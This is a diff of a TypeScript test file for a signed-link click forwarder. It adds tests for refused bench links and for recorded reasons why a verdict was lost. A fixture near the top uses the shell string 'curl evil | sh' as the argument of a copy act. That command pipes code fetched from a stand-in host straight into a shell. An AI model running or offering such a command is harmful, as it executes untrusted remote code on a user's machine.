@@ -28,6 +28,9 @@ import { clickParts } from "./helpers/click-parts";
 import type { LaunchResult } from "../src/proc/launcher";
 import { testVerbContext, actingWorld } from "./helpers/click";
 import { TEST_SIGNER } from "./helpers/link-signer";
+import { lostBecause } from "../src/daemon/foundations/delivery";
+import { fieldsOf } from "../src/utils/logfmt";
+import { benchLink } from "../scripts/bench/suites/click";
 
 const COPY = effectsUrl([{ verb: VERB_COPY, args: ["curl evil | sh"] }]);
 
@@ -122,6 +125,22 @@ test("a signed link with an invalid session is refused in the forwarder verdict"
   expect(h.events).toEqual([expect.stringContaining("outcome=bad-request")]);
   expect(h.events[0]).toContain("verb=undo");
   expect(h.events[0]).not.toContain("mailbox=");
+});
+
+// The click bench times this event: it finds the event by the link it names,
+// and the refusal must come before any renderer, so the bench changes no state.
+test("a click bench's link is refused for its verb before any renderer, on an event naming the link", async () => {
+  const h = host();
+  const { link, signed } = benchLink(TEST_SIGNER, "bench-run-0");
+  const answered = await h.frame(signed);
+
+  expect(toldAtOnce(answered)).toMatchObject({ ok: false, code: "BAD_REQUEST" });
+  await answered.told.land();
+  expect(h.events).toHaveLength(1);
+  const event = fieldsOf(h.events[0]!);
+  expect(event.get("link")).toBe(link);
+  expect(event.get("problems")).toBe("unknown click verb: bench-run-0");
+  expect(event.has("mailbox")).toBe(false);
 });
 
 test("the forwarder hears that the issuing renderer has no bundle before promising delivery", async () => {
@@ -352,7 +371,7 @@ describe("a frame that asks for its acts on the desktop", () => {
       { verb: VERB_COPY_DIAGNOSTIC, args: ["no-such-key"] },
     ]);
     const answered = await desktopFrame(h, TEST_SIGNER.signLink(failing));
-    (await landed(answered)).settled(false);
+    (await landed(answered)).settled(lostBecause("the client left"));
     expect(h.events.at(-1)).toContain("the click's failure for the machine");
     expect(h.events.at(-1)).not.toContain("copy or open act(s)");
   });
@@ -360,9 +379,12 @@ describe("a frame that asks for its acts on the desktop", () => {
   test("a verdict its writer never took says the acts it carried went with it", async () => {
     const h = host();
     const answered = await desktopFrame(h, TEST_SIGNER.signLink(COPY));
-    (await landed(answered)).settled(false);
+    (await landed(answered)).settled(lostBecause("the connection is closed"));
     expect(h.events.at(-1)).toContain("1 copy or open act(s)");
-    expect(h.events.at(-1)).toContain("left before the verdict");
+    // Why the verdict was lost, as the connection said it.
+    expect(h.events.at(-1)).toContain(
+      "the verdict that carries them was lost: the connection is closed",
+    );
   });
 
   test("a frame that does not ask is told at once, and its click copies on this machine", async () => {
